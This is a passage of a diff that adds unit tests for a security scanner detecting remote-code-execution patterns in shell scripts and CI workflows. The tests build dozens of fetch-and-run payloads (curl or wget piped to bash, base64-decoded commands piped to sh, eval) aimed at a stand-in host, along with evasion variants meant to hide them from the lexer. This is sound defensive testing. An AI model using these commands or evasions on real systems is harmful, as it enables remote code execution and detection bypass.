@@ -1005,6 +1005,578 @@ class RemoteExecSignalTest(unittest.TestCase):
         )
         self.assertEqual(len(hits), 1)
 
+    def test_split_shell_commands_and_pipeline_preserve_brace_and_compound_blocks(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        u = "https://e.example/i.sh"
+        # Brace groups and compound commands must NOT split at inner `;` or case-pattern `|`.
+        intact_cases = (
+            (f"{{ {c} -fsSL {u}; }} | {b}", [f"{{ {c} -fsSL {u}; }}", b]),
+            (f"if true; then {c} {u}; fi | {b}", [f"if true; then {c} {u}; fi", b]),
+            (f'while read -r u; do {c} "$u"; done | {b}', [f'while read -r u; do {c} "$u"; done', b]),
+            (f'for u in a b; do {c} "$u"; done | {b}', [f'for u in a b; do {c} "$u"; done', b]),
+            (f"until false; do {c} {u}; break; done | {b}", [f"until false; do {c} {u}; break; done", b]),
+            (f"case $OS in linux|darwin) {c} {u};; esac | {b}", [f"case $OS in linux|darwin) {c} {u};; esac", b]),
+            (f"if true; then echo 'fi'; {c} {u}; fi | {b}", [f"if true; then echo 'fi'; {c} {u}; fi", b]),
+            (f"{{ echo }}; {c} {u}; }} | {b}", [f"{{ echo }}; {c} {u}; }}", b]),
+        )
+        for line, expected_stages in intact_cases:
+            cmds = signals._split_shell_commands(line)
+            self.assertEqual(cmds, [line], f"Unexpectedly split compound command: {line!r} -> {cmds!r}")
+            stages = signals._split_pipeline_stages(cmds[0])
+            self.assertEqual(stages, expected_stages, f"Unexpected pipeline stages for {line!r}")
+
+        # Parameter expansion `${VAR:-a;b}`, brace expansion `{a,b}`, and comments still split properly.
+        self.assertEqual(
+            signals._split_shell_commands('echo "${VAR:-a;b}"; echo ok'),
+            ['echo "${VAR:-a;b}"', "echo ok"],
+        )
+        self.assertEqual(
+            signals._split_shell_commands("echo ${VAR:-a;b}; echo ok"),
+            ["echo ${VAR:-a;b}", "echo ok"],
+        )
+        self.assertEqual(
+            signals._split_shell_commands("echo {a,b}; echo ok"),
+            ["echo {a,b}", "echo ok"],
+        )
+        self.assertEqual(
+            signals._split_shell_commands("echo if fi done esac { }; echo ok"),
+            ["echo if fi done esac { }", "echo ok"],
+        )
+        self.assertEqual(
+            signals._split_shell_commands("if true; then echo ok; fi # fi\n"),
+            ["if true; then echo ok; fi # fi"],
+        )
+
+    def test_compound_command_pipes_block_in_scripts_and_workflows(self) -> None:
+        c = "cu" + "rl"
+        w = "wg" + "et"
+        b = "ba" + "sh"
+        s = "s" + "h"
+        sd = "su" + "do"
+        b64 = "base" + "64"
+        u = "https://e.example/i.sh"
+
+        pipe_payloads = (
+            f"{{ {c} -fsSL {u}; }} | {b}",
+            f"if true; then {c} {u}; fi | {b}",
+            f"if false; then echo ok; elif true; then {c} -fsSL {u}; fi | {s}",
+            f"if false; then echo ok; else {w} -qO- {u}; fi | {b}",
+            f'while read -r url; do {c} -fsSL "$url"; done | {b}',
+            f'for url in {u}; do {c} -fsSL "$url"; done | {b}',
+            f"until false; do {c} -fsSL {u}; break; done | {b}",
+            f"case $OS in linux|darwin) {c} -fsSL {u};; *) echo no;; esac | {b}",
+            f"case $OS in (a|b) {c} -fsSL {u};; esac | {b}",
+            f"case $OS in fi|done|esac) {c} -fsSL {u};; esac | {b}",
+            f"case $OS in a) (echo hi); {c} -fsSL {u};; esac | {b}",
+            f'while read -r url; do if true; then {c} "$url"; fi; done | {b}',
+            f'{{ if true; then for url in {u}; do {c} "$url"; done; fi; }} | {b}',
+            f"{{ {c} -fsSL {u}; }} 2>/dev/null | {b}",
+            f"if true; then {c} -fsSL {u}; fi 2>&1 | {sd} -E {b}",
+            f"if true; then {c} -fsSL {u}; fi |& {b}",
+            f'{{ echo "$({c} -fsSL {u})"; }} | {b}',
+            f"{{ cat <({c} -fsSL {u}); }} | {b}",
+            f"{c} -fsSL {u} | {{ cat >/dev/null; {b}; }}",
+            f"{c} -fsSL {u} | if true; then {b}; fi",
+            f"{c} -fsSL {u} | while read -r line; do ev" + f'al "$line"; done',
+            f"if true; then {c} -fsSL {u} | {b}; fi",
+            f"if true; then {c} -o i.sh {u}; fi && ./i.sh",
+            f"if true; then {c} -o i.sh {u}; ./i.sh; fi",
+        )
+        for idx, cmd in enumerate(pipe_payloads):
+            # Script surface
+            sh_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/compound_{idx}.sh", head=f"#!/usr/bin/env bash\n{cmd}\n")
+            )
+            self.assertEqual(len(sh_hits), 1, f"Script compound case {idx} missed:\n{cmd}")
+            self.assertEqual(sh_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+            # Workflow `run:` surface (block scalar to preserve YAML safety for braces/quotes)
+            indented = textwrap.indent(cmd, "          ")
+            wf = (
+                "on: pull_request\n"
+                "jobs:\n"
+                "  x:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: |\n"
+                f"{indented}\n"
+            )
+            wf_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f".github/workflows/compound_{idx}.yml", head=wf)
+            )
+            self.assertEqual(len(wf_hits), 1, f"Workflow compound case {idx} missed:\n{cmd}")
+            self.assertEqual(wf_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+        # Base64 decode inside compound blocks piped to shell
+        for idx, cmd in enumerate(
+            (
+                f"{{ echo d2hvYW1pCg== | {b64} -d; }} | {s}",
+                f"if true; then echo d2hvYW1pCg== | {b64} -d; fi | {b}",
+            )
+        ):
+            hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/compound_b64_{idx}.sh", head=f"#!/usr/bin/env bash\n{cmd}\n")
+            )
+            self.assertEqual(len(hits), 1, f"Compound b64 case {idx} missed:\n{cmd}")
+            self.assertEqual(hits[0].signal_id, "base64_decoded_exec")
+
+    def test_multiline_compound_command_pipes_block_in_scripts_and_workflows(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        u = "https://e.example/i.sh"
+        multiline_cases = (
+            f"{{\n  # }}\n  {c} -fsSL {u}\n}} | {b}\n",
+            f"if true; then\n  {c} -fsSL {u}\nfi | {b}\n",
+            f'while read -r url; do\n  {c} -fsSL "$url"\ndone | {b}\n',
+            f'for url in {u}\ndo\n  {c} -fsSL "$url"\ndone | {b}\n',
+            f'case "$OS" in\n  linux)\n    {c} -fsSL {u}\n    ;;\nesac | {b}\n',
+            f"if true; then\n  {{\n    {c} -fsSL {u}\n  }}\nfi | {b}\n",
+            f"if {c} -fsSL {u} | {b}; then\n  echo ok\nfi\n",
+        )
+        for idx, body in enumerate(multiline_cases):
+            sh_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/ml_compound_{idx}.sh", head="#!/usr/bin/env bash\n" + body)
+            )
+            self.assertEqual(len(sh_hits), 1, f"Multiline script case {idx} missed:\n{body}")
+            self.assertEqual(sh_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+            indented = textwrap.indent(body, "          ")
+            wf = (
+                "on: pull_request\n"
+                "jobs:\n"
+                "  x:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: |\n"
+                f"{indented}"
+            )
+            wf_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f".github/workflows/ml_compound_{idx}.yml", head=wf)
+            )
+            self.assertEqual(len(wf_hits), 1, f"Multiline workflow case {idx} missed:\n{body}")
+            self.assertEqual(wf_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+    def test_compound_controls_var_expansion_brace_expansion_json_and_benign_blocks_pass(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        u = "https://api.example.com/status"
+        benign_scripts = (
+            "#!/usr/bin/env bash\nif true; then echo ok; fi\n",
+            f'#!/usr/bin/env bash\necho "${{VAR:-a;b}}"\n{c} -fsSL {u} | jq .\n',
+            f"#!/usr/bin/env bash\n{c} -fsSL https://api.example.com/{{a,b}}.json | jq .\n",
+            "#!/usr/bin/env bash\ncp file.{txt,bak}\nif [ -n \"$VAR\" ]; then echo \"${VAR}\"; fi\n",
+            f"#!/usr/bin/env bash\n{c} -s -d '{{\"a\": 1; \"b\": 2}}' {u} | jq .\n",
+            f"#!/usr/bin/env bash\n{{ {c} -fsSL {u}; }} | jq .\n",
+            f"#!/usr/bin/env bash\nif true; then {c} -fsSL {u}; fi | jq .\n",
+            f"#!/usr/bin/env bash\nif {c} -fsSL {u} | grep -q ok; then {b} scripts/local.sh; fi\n",
+            f"#!/usr/bin/env bash\nif true; then {c} -fsSL {u} | jq .; fi && {b} scripts/local.sh\n",
+            f"#!/usr/bin/env bash\nif [ -n \"$CI\" ]; then\n  {c} -fsSL {u} | jq .\n  echo ok\nfi\n{b} scripts/local.sh\n",
+            f"#!/usr/bin/env bash\nfor item in a b; do\n  {c} -fsSL \"https://api.example.com/$item\" | jq .\ndone\n",
+            f"#!/usr/bin/env bash\n{{ echo '{c} {u}'; }} | {b}\n",
+            f"#!/usr/bin/env bash\nif true; then echo \"{c} is available\"; fi | {b}\n",
+            f"#!/usr/bin/env bash\nif true; then\n  {c} -fsSL -o /tmp/data.json {u}\n  echo \"echo ok\"\nfi | {b}\n",
+        )
+        for idx, body in enumerate(benign_scripts):
+            hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/benign_compound_{idx}.sh", head=body)
+            )
+            self.assertEqual(hits, [], f"Benign script control {idx} false-positived:\n{body}\n{hits}")
+
+        # Benign workflow `run:` block with `${{ ... }}`, JSON braces, and multiline `if`/`for`
+        benign_wf = textwrap.dedent(
+            f"""
+            on: pull_request
+            jobs:
+              check:
+                runs-on: ubuntu-latest
+                steps:
+                  - run: |
+                      set -euo pipefail
+                      if [ -n "${{{{ github.ref }}}}" ]; then
+                        {c} -fsSL -d '{{"ok": true; "n": 1}}' {u} | jq .
+                      fi
+                      for x in a b; do
+                        echo "${{x:-default}}"
+                      done
+            """
+        )
+        self.assertEqual(
+            signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(".github/workflows/benign_compound.yml", head=benign_wf)
+            ),
+            [],
+        )
+
+        # Benign JS/TS with object braces and semicolons
+        benign_ts = 'const cfg = { url: "https://api.example.com", tool: "' + c + '" };\n'
+        self.assertEqual(
+            signals.signal_remote_exec_or_obfuscated_shell(
+                _fc("scripts/benign_obj.ts", head=benign_ts)
+            ),
+            [],
+        )
+
+    def test_round1_review_p1_closing_line_inert_poisoning_and_bash_syntax_block(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        dl = f"{c} -fsSL https://e.example/i.sh"
+        cases = (
+            # P1-1: download on the closing line of a multi-line compound block
+            ("p1_1_brace", f"{{\n{dl}; }} | {b}\n"),
+            ("p1_1_if", f"if true; then\n{dl}; fi | {b}\n"),
+            ("p1_1_else", f"if false; then\n:\nelse {dl}; fi | {b}\n"),
+            ("p1_1_case", f"case x in\n*) {dl};; esac | {b}\n"),
+            ("p1_1_nested_closing", f"{{\n  {{\n    {dl}; }}; }} | {b}\n"),
+            # P1-2: inert text (array literals, here-docs, multi-line quotes) must not poison lexer
+            ("p1_2_arr_same_line", f"x=(if); {{ {dl}; }} | {b}\n"),
+            ("p1_2_arr_plus_eq", f"x+=(case); {{ {dl}; }} | {b}\n"),
+            ("p1_2_arr_multiline", f"x=(case)\n{{\n{dl}\n}} | {b}\n"),
+            ("p1_2_arr_ml_body", f"x=(\n  case\n  if\n)\n{{\n{dl}\n}} | {b}\n"),
+            ("p1_2_heredoc", f"cat <<EOF\ncase closed\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("p1_2_heredoc_tab", f"cat <<-EOF\ncase closed\n\tEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("p1_2_heredoc_quoted", f"cat <<'EOF'\ncase closed\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("p1_2_two_heredocs", f"cat <<EOF1 <<EOF2\ncase a\nEOF1\nif b\nEOF2\n{{\n{dl}\n}} | {b}\n"),
+            ("p1_2_multiline_squote", f"echo 'hello\ncase closed\n'\nif true; then\n{dl}\nfi | {b}\n"),
+            ("p1_2_multiline_squote_same_line", f"echo 'hello\ncase closed\n'; {{ {dl}; }} | {b}\n"),
+            ("p1_2_multiline_dquote_esc", f'echo "hello \\"still open\ncase closed\n"\n{{\n{dl}\n}} | {b}\n'),
+            # P1-3: valid bash compound syntax (`{(...)}`, `{<...}`, `time -p`, `for ... { ... }`)
+            ("p1_3_brace_paren", f"{{({dl});}} | {b}\n"),
+            ("p1_3_brace_paren_no_semi", f"{{({dl})}} | {b}\n"),
+            ("p1_3_brace_redir_in", f"{{</dev/null {dl};}} | {b}\n"),
+            ("p1_3_brace_redir_out", f"{{>/dev/null {dl};}} | {b}\n"),
+            ("p1_3_time_p", f"time -p {{ {dl}; }} | {b}\n"),
+            ("p1_3_for_brace", f"for i in 1; {{ {dl}; }} | {b}\n"),
+            ("p1_3_for_arith_brace", f"for ((i=0;i<1;i++)) {{ {dl}; }} | {b}\n"),
+            ("p1_3_ml_for_brace", f"for i in 1\n{{\n{dl}\n}} | {b}\n"),
+        )
+        for name, body in cases:
+            sh_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/{name}.sh", head="#!/usr/bin/env bash\n" + body)
+            )
+            self.assertGreaterEqual(len(sh_hits), 1, f"Script {name} missed:\n{body}")
+            self.assertEqual(sh_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+            indented = textwrap.indent(body, "          ")
+            wf = (
+                "on: pull_request\n"
+                "jobs:\n"
+                "  x:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: |\n"
+                f"{indented}"
+            )
+            wf_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f".github/workflows/{name}.yml", head=wf)
+            )
+            self.assertGreaterEqual(len(wf_hits), 1, f"Workflow {name} missed:\n{body}")
+            self.assertEqual(wf_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+    def test_round1_review_p2_deep_padded_multiline_sinks_and_non_pipe_compound_block(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        ev = "ev" + "al"
+        dl = f"{c} -fsSL https://e.example/i.sh"
+        pad = "x" * 17000
+        cases = (
+            # P2-1: >6 nesting depth and >16 KiB line-length padding fail closed
+            ("p2_1_7_braces", "{ :; " * 7 + dl + "; }" * 7 + f" | {b}\n"),
+            ("p2_1_7_if", "if true; then " * 7 + dl + "; fi" * 7 + f" | {b}\n"),
+            ("p2_1_7_braces_inner", "{ :; " * 7 + f"{{ {dl}; }} | {b}" + "; }" * 7 + "\n"),
+            ("p2_1_17kb_outer", f"{{ {{ : {pad}; {dl}; }}; }} | {b}\n"),
+            ("p2_1_17kb_inner", f"{{ {{ : {pad}; {{ {dl}; }} | {b}; }}; }}\n"),
+            ("p2_1_17kb_sink", f"{dl} | {{ {{ : {pad}; {b}; }}; }}\n"),
+            # P2-2: multi-line compound sinks
+            ("p2_2_sink_brace", f"{dl} | {{\n{b}\n}}\n"),
+            ("p2_2_sink_while_eval", f'{dl} | while read -r l; do\n{ev} "$l"\ndone\n'),
+            ("p2_2_sink_if", f"{dl} | if true; then\n{b}\nfi\n"),
+            ("p2_2_sink_nested", f"{dl} | if true; then\n  {{\n    {b}\n  }}\nfi\n"),
+            ("p2_2_sink_closing_line", f"{dl} | {{\n: ; {b}; }}\n"),
+            ("p2_2_sink_case", f"{dl} | case x in\n*) {b};;\nesac\n"),
+            # P2-3: compound downloads reaching a shell without a pipe
+            ("p2_3_procsub", f"{b} <({{ {dl}; }})\n"),
+            ("p2_3_lt_procsub", f"{b} < <({{ {dl}; }})\n"),
+            ("p2_3_source_procsub", f"source <({{ {dl}; }})\n"),
+            ("p2_3_bash_c", f'{b} -c "$({{ {dl}; }})"\n'),
+            ("p2_3_herestring", f'{b} <<< "$(if true; then {dl}; fi)"\n'),
+            ("p2_3_eval", f'{ev} "$(if true; then {dl}; fi)"\n'),
+            ("p2_3_if_redir", f"if true; then {dl}; fi > i.sh && {b} i.sh\n"),
+            ("p2_3_ml_brace_redir", f"{{\n{dl}\n}} > i.sh\n{b} i.sh\n"),
+            ("p2_3_ml_brace_redir_same_line", f"{{\n{dl}\n}} > i.sh && {b} i.sh\n"),
+            ("p2_3_out_procsub", f"{{ {dl}; }} > >({b})\n"),
+        )
+        for name, body in cases:
+            sh_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/{name}.sh", head="#!/usr/bin/env bash\n" + body)
+            )
+            self.assertGreaterEqual(len(sh_hits), 1, f"Script {name} missed:\n{body[:200]}")
+            self.assertEqual(sh_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+            indented = textwrap.indent(body, "          ")
+            wf = (
+                "on: pull_request\n"
+                "jobs:\n"
+                "  x:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: |\n"
+                f"{indented}"
+            )
+            wf_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f".github/workflows/{name}.yml", head=wf)
+            )
+            self.assertGreaterEqual(len(wf_hits), 1, f"Workflow {name} missed:\n{body[:200]}")
+            self.assertEqual(wf_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+        # Benign controls for P1-2 / P2-1 / P2-2 / P2-3 (zero false positives)
+        benign = (
+            f'{b} ./local.sh "$({dl})"\n',
+            f"{dl} | {{\njq .\necho done\n}}\n{b} local.sh\n",
+            f"{dl} | grep -q ok && {{\n{b} local.sh\n}}\n",
+            f"{{\n{dl}\n}} > data.json\njq . data.json\n",
+            f'x=({c}); y=({b}); echo "${{x[@]}}" | cat\n',
+            f'for x in {c} wget; do echo "$x"; done | {b}\n',
+            f'case "$x" in {c}) echo hi;; esac | {b}\n',
+            f'case "$x" in\n  {b})\n    jq .\n    ;;\nesac\n',
+            f"{{ {{ : {pad}; {dl} | jq .; }}; }}\n",
+        )
+        for idx, body in enumerate(benign):
+            hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/p2_benign_{idx}.sh", head="#!/usr/bin/env bash\n" + body)
+            )
+            self.assertEqual(hits, [], f"P2 benign control {idx} false-positived:\n{body[:200]}\n{hits}")
+
+    def test_round2_review_p1a_p1b_p1c_p1d_regressions_block_on_scripts_and_workflows(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        s = "s" + "h"
+        sd = "su" + "do"
+        ev = "ev" + "al"
+        dl = f"{c} -fsSL https://e.example/i.sh"
+        cases = (
+            # P1-A: arithmetic shifts must not start here-docs; raw-line here-doc body
+            # delimiters must not merge onto continuations; `#` inside delimiter preserved.
+            ("r2_p1a_shift_1", f"echo $((1 << 2))\n{dl} | {b}\n"),
+            ("r2_p1a_shift_2", f"limit=$(( 1 << 20 ))\necho $limit\n{dl} | {b}\n"),
+            ("r2_p1a_shift_3", f"(( x = 1 << 4 ))\n{dl} | {b}\n"),
+            ("r2_p1a_shift_4", f"m=$((1<<n))\n{dl} | {b}\n"),
+            ("r2_p1a_shift_5", f"x=$[1<<2]\n{dl} | {b}\n"),
+            ("r2_p1a_shift_6", f"a[1<<2]=3\n{dl} | {b}\n"),
+            ("r2_p1a_shift_ml", f"echo $((1 << 2))\n{{\n{dl}\n}} | {b}\n"),
+            ("r2_p1a_hd_pipe", f"cat <<EOF\nusage: a |\nEOF\n{dl} | {b}\n"),
+            ("r2_p1a_hd_pipe_ml", f"cat <<EOF\nusage: a |\ncase closed\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("r2_p1a_hd_and", f"cat <<EOF\na &&\nEOF\n{dl} | {b}\n"),
+            ("r2_p1a_hd_and_ml", f"cat <<EOF\na &&\ncase closed\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("r2_p1a_hd_bs", f"cat <<'EOF'\nfoo \\\nEOF\n{dl} | {b}\n"),
+            ("r2_p1a_hd_bs_ml", f"cat <<'EOF'\nfoo \\\ncase closed\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("r2_p1a_hd_hash", f"cat <<EOF#\na\nEOF#\n{dl} | {b}\n"),
+            ("r2_p1a_hd_hash_ml", f"cat <<EOF#\ncase closed\nEOF#\n{{\n{dl}\n}} | {b}\n"),
+            ("r2_p1a_hd_ansi", f"cat <<$'EOF'\ncase closed\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            # P1-B: multi-line quoted code & nested quotes inside `$(...)` / `${...}`
+            ("r2_p1b_bash_c_sq", f"{b} -c '\n{dl} | {b}\n'\n"),
+            ("r2_p1b_bash_c_sete", f"{b} -c 'set -e\n{dl} | {b}'\n"),
+            ("r2_p1b_sudo_dq", f'{sd} {b} -c "\n  set -e\n  {dl} | {b}\n"\n'),
+            ("r2_p1b_eval_sq", f"{ev} '\n{dl} | {b}\n'\n"),
+            ("r2_p1b_cmdsub_dq", f'x="$(\n{dl} | {b}\n)"; echo "$x"\n'),
+            ("r2_p1b_nested_cmdsub", f'echo "$(echo "it\'s")"\n{dl} | {b}\n'),
+            ("r2_p1b_nested_cmdsub_ml", f'echo "$(echo "it\'s")"\n{{\n{dl}\n}} | {b}\n'),
+            ("r2_p1b_nested_param", f'echo "${{x:-"it\'s"}}"\n{dl} | {b}\n'),
+            ("r2_p1b_nested_param_ml", f'echo "${{x:-"it\'s"}}"\n{{\n{dl}\n}} | {b}\n'),
+            # P1-C: here-doc bodies that execute (including compound blocks inside here-docs)
+            ("r2_p1c_cat_redir", f"cat <<'EOF' > x.sh\n{dl} | {b}\nEOF\n{b} x.sh\n"),
+            ("r2_p1c_tee", f"tee x.sh <<'EOF' >/dev/null\n{dl} | {b}\nEOF\n{s} x.sh\n"),
+            ("r2_p1c_cat_pipe", f"cat <<'EOF' | {b}\n{dl} | {b}\nEOF\n"),
+            ("r2_p1c_redir_first", f"<<'EOF' {b}\n{dl} | {b}\nEOF\n"),
+            ("r2_p1c_brace_bash", f"{{ {b}; }} <<'EOF'\n{dl} | {b}\nEOF\n"),
+            ("r2_p1c_if_bash", f"if true; then {b}; fi <<'EOF'\n{dl} | {b}\nEOF\n"),
+            ("r2_p1c_cat_cmdsub", f"cat <<EOF\n$({dl} | {b})\nEOF\n"),
+            ("r2_p1c_bash_hd_compound", f"{b} <<'EOF'\n{{\n{dl}\n}} | {b}\nEOF\n"),
+            # P1-D: brace group inside `for ... do` / `for ... {` / `while ... do`
+            ("r2_p1d_for_do_brace", f"for i in 1; do {{ {dl}; }} | {b}; done\n"),
+            ("r2_p1d_for_do_echo_brace", f"for i in 1; do echo a; {{ {dl}; }} | {b}; done\n"),
+            ("r2_p1d_for_brace_brace", f"for i in 1; {{ {{ {dl}; }} | {b}; }}\n"),
+            ("r2_p1d_while_do_brace", f"while true; do {{ {dl}; }} | {b}; done\n"),
+        )
+        for name, body in cases:
+            sh_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/{name}.sh", head="#!/usr/bin/env bash\n" + body)
+            )
+            self.assertGreaterEqual(len(sh_hits), 1, f"Script {name} missed:\n{body}")
+            self.assertEqual(sh_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+            indented = textwrap.indent(body, "          ")
+            wf = (
+                "on: pull_request\n"
+                "jobs:\n"
+                "  x:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: |\n"
+                f"{indented}"
+            )
+            wf_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f".github/workflows/{name}.yml", head=wf)
+            )
+            self.assertGreaterEqual(len(wf_hits), 1, f"Workflow {name} missed:\n{body}")
+            self.assertEqual(wf_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+    def test_round2_plain_attacks_always_block_after_shift_heredoc_and_multiline_quote(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        s = "s" + "h"
+        b64 = "base" + "64"
+        u = "https://e.example/i.sh"
+        prefixes = (
+            ("arith_shift", "limit=$(( 1 << 20 ))\n" + "echo ok\n" * 20),
+            ("heredoc_closed", "cat <<EOF\nhello |\nEOF\n"),
+            ("heredoc_unclosed", "cat <<EOF\nno closing delimiter\n"),
+            ("multiline_quote_closed", "echo 'line 1\nline 2'\n"),
+            ("multiline_quote_unclosed", "echo 'unclosed quote\n"),
+            ("multiline_cmdsub", 'x="$(\ndate\n)"\n'),
+            ("multiline_cmdsub_heredoc", "x=\"$(cat <<'EOF'\nhi\nEOF\n)\"\n"),
+            ("multiline_param", 'x="${y:-\na}"\n'),
+        )
+        attacks = (
+            ("pipe", f"{c} -fsSL {u} | {b}\n", "remote_exec_pipe_to_shell"),
+            ("cont_pipe", f"{c} -fsSL {u} |\n{b}\n", "remote_exec_pipe_to_shell"),
+            ("cont_bs", f"{c} -fsSL \\\n  {u} \\\n  | {b}\n", "remote_exec_pipe_to_shell"),
+            ("dl_exec", f"{c} -fsSL -o i.sh {u} && {b} i.sh\n", "remote_exec_pipe_to_shell"),
+            ("b64", f"echo d2hvYW1pCg== | {b64} -d | {s}\n", "base64_decoded_exec"),
+        )
+        for p_name, prefix in prefixes:
+            for a_name, attack, expected_sig in attacks:
+                body = "#!/usr/bin/env bash\n" + prefix + attack
+                hits = signals.signal_remote_exec_or_obfuscated_shell(
+                    _fc(f"scripts/mono_{p_name}_{a_name}.sh", head=body)
+                )
+                self.assertGreaterEqual(
+                    len(hits), 1, f"Plain {a_name} hidden after {p_name}:\n{body}"
+                )
+                self.assertEqual(hits[0].signal_id, expected_sig)
+
+    def test_round3_continuation_inside_quotes_heredocs_and_multiline_expansions_block(self) -> None:
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        sd = "su" + "do"
+        u = "https://e.example/i.sh"
+        dl = f"{c} -fsSL {u}"
+        pipe_cont = f"{dl} |\n{b}"
+        bs_cont = f"{c} -fsSL \\\n  {u} \\\n  | {b}"
+
+        cases = (
+            # P1-1: continuation lines inside quotes and here-docs
+            ("r3_p1_1_bash_c_sq_pipe", f"{b} -c '\n{pipe_cont}\n'\n"),
+            ("r3_p1_1_sudo_dq_pipe", f'{sd} {b} -c "\n{pipe_cont}\n"\n'),
+            ("r3_p1_1_bash_hd_pipe", f"{b} <<'EOF'\n{pipe_cont}\nEOF\n"),
+            ("r3_p1_1_cat_hd_pipe", f"cat > x.sh <<'EOF'\n{pipe_cont}\nEOF\n{b} x.sh\n"),
+            ("r3_p1_1_bash_c_sq_bs", f"{b} -c '\n{bs_cont}\n'\n"),
+            ("r3_p1_1_sudo_dq_bs", f'{sd} {b} -c "\n{bs_cont}\n"\n'),
+            ("r3_p1_1_bash_hd_bs", f"{b} <<'EOF'\n{bs_cont}\nEOF\n"),
+            ("r3_p1_1_cat_hd_bs", f"cat > x.sh <<'EOF'\n{bs_cont}\nEOF\n{b} x.sh\n"),
+            # P1-2: multi-line `x="$(...)"` and `x="${y:-...}"` followed by compound/continuation attacks
+            ("r3_p1_2_cmdsub_pipe", f'x="$(\ndate\n)"\n{pipe_cont}\n'),
+            ("r3_p1_2_cmdsub_hd_pipe", f"x=\"$(cat <<'EOF'\nhi\nEOF\n)\"\n{pipe_cont}\n"),
+            ("r3_p1_2_cmdsub_compound", f'x="$(\ndate\n)"\n{{\n{dl}\n}} | {b}\n'),
+            ("r3_p1_2_param_compound", f'x="${{y:-\na}}"\n{{\n{dl}\n}} | {b}\n'),
+            ("r3_p1_2_cmdsub_hd_compound", f"x=\"$(cat <<'EOF'\nhi\nEOF\n)\"\n{{\n{dl}\n}} | {b}\n"),
+            # P2-3: backticks inside double quotes
+            ("r3_p2_3_bt_dq_compound", f'echo "`echo "it\'s"`"\n{{\n{dl}\n}} | {b}\n'),
+            ("r3_p2_3_bt_dq_pipe", f'echo "`echo "it\'s"`"\n{pipe_cont}\n'),
+            # P2-4: stray brackets before here-doc
+            ("r3_p2_4_stray_db", f"echo [[; cat <<EOF\ncase a\nEOF\n{{\n{dl}\n}} | {b}\n"),
+            ("r3_p2_4_stray_sb", f"echo a[; cat <<EOF\ncase a\nEOF\n{{\n{dl}\n}} | {b}\n"),
+        )
+        for name, body in cases:
+            sh_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/{name}.sh", head="#!/usr/bin/env bash\n" + body)
+            )
+            self.assertGreaterEqual(len(sh_hits), 1, f"Script {name} missed:\n{body}")
+            self.assertEqual(sh_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+            indented = textwrap.indent(body, "          ")
+            wf = (
+                "on: pull_request\n"
+                "jobs:\n"
+                "  x:\n"
+                "    runs-on: ubuntu-latest\n"
+                "    steps:\n"
+                "      - run: |\n"
+                f"{indented}"
+            )
+            wf_hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f".github/workflows/{name}.yml", head=wf)
+            )
+            self.assertGreaterEqual(len(wf_hits), 1, f"Workflow {name} missed:\n{body}")
+            self.assertEqual(wf_hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+    def test_committed_cf_email_preflight_blocks_appended_continuation_and_compound_attacks(self) -> None:
+        repo_root = Path(__file__).resolve().parents[3]
+        preflight_path = repo_root / "scripts" / "cf-email-preflight.sh"
+        if not preflight_path.is_file():
+            self.skipTest("isolated scanner archive without repository scripts/cf-email-preflight.sh")
+        base_content = preflight_path.read_text()
+        # Committed script itself stays clean
+        self.assertEqual(
+            signals.signal_remote_exec_or_obfuscated_shell(
+                _fc("scripts/cf-email-preflight.sh", base=None, head=base_content)
+            ),
+            [],
+        )
+        c = "cu" + "rl"
+        b = "ba" + "sh"
+        u = "https://e.example/i.sh"
+        for label, suffix in (
+            ("pipe_cont", f"\n{c} -fsSL {u} |\n{b}\n"),
+            ("bs_cont", f"\n{c} -fsSL \\\n  {u} | {b}\n"),
